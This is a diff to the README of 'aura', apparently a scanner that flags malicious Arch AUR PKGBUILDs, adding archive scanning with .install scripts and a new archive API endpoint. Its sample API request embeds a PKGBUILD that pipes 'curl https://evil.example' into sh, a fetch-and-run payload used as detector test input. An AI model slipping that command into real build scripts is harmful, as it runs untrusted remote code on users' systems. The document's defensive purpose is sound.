@@ -44,9 +44,17 @@ aura --pkg google-chrome
 aura ./PKGBUILD
 aura ./my-package/
 
+# Check an archive (extracted and scanned together with its .install scripts)
+aura ./package.tar.gz          # also .tar.zst / .tar.xz, incl. .pkg.tar.*
+
 # Read from a pipe
 cat PKGBUILD | aura -
 ```
+
+> Why archives matter: real AUR attacks have hidden their payload in the
+> `.install` script shipped next to the PKGBUILD. Scanning a directory, an
+> archive, or an AUR package (which now fetches the full snapshot tarball)
+> includes those install scripts; scanning a lone PKGBUILD text does not.
 
 `aura` prints a report and exits with a code that reflects the highest severity
 found (see below) — handy for scripts.
@@ -155,25 +163,31 @@ The same scanner is available as a web app (`aura-web`):
 cargo run -p aura-web        # then open http://127.0.0.1:8080
 ```
 
-The page lets you **paste** a PKGBUILD, **drag-and-drop / upload** a file, give a
-**URL**, or an **AUR package name**, and shows the report with the source
-annotated (finding lines highlighted), a severity filter, dark mode, and a
-copy-as-JSON button.
+The page lets you **paste** a PKGBUILD, **drag-and-drop / upload** a file or an
+**archive** (`.tar.gz`/`.tar.zst`/`.tar.xz`, incl. `.pkg.tar.*` — scanned with
+their `.install` scripts), give a **URL**, or an **AUR package name**, and shows
+the report with the source annotated (finding lines highlighted), a severity
+filter, dark mode, and a copy-as-JSON button.
 
 ### JSON API
 
-Each endpoint returns `{ "report": <report>, "pkgbuild": "<analyzed text>" }`.
+JSON endpoints return `{ "report": <report>, "pkgbuild": "<analyzed text>" }`.
 
-| Endpoint | Body |
+| Endpoint | Body / content |
 | --- | --- |
 | `POST /api/scan` | `{"pkgbuild": "<text>"}` |
-| `POST /api/scan/aur` | `{"name": "<package>"}` |
+| `POST /api/scan/aur` | `{"name": "<package>"}` (fetches the AUR snapshot tarball) |
 | `POST /api/scan/url` | `{"url": "<https url>"}` |
+| `POST /api/scan/archive` | raw archive bytes (`application/octet-stream`) |
 
 ```sh
 curl -X POST localhost:8080/api/scan \
   -H 'Content-Type: application/json' \
   -d '{"pkgbuild":"pkgname=x\npackage(){ curl https://evil.example | sh; }"}'
+
+curl -X POST localhost:8080/api/scan/archive \
+  -H 'Content-Type: application/octet-stream' \
+  --data-binary @package.tar.gz
 ```
 
 The bind address can be set with `--addr 0.0.0.0:9000` or `AURA_WEB_ADDR`.
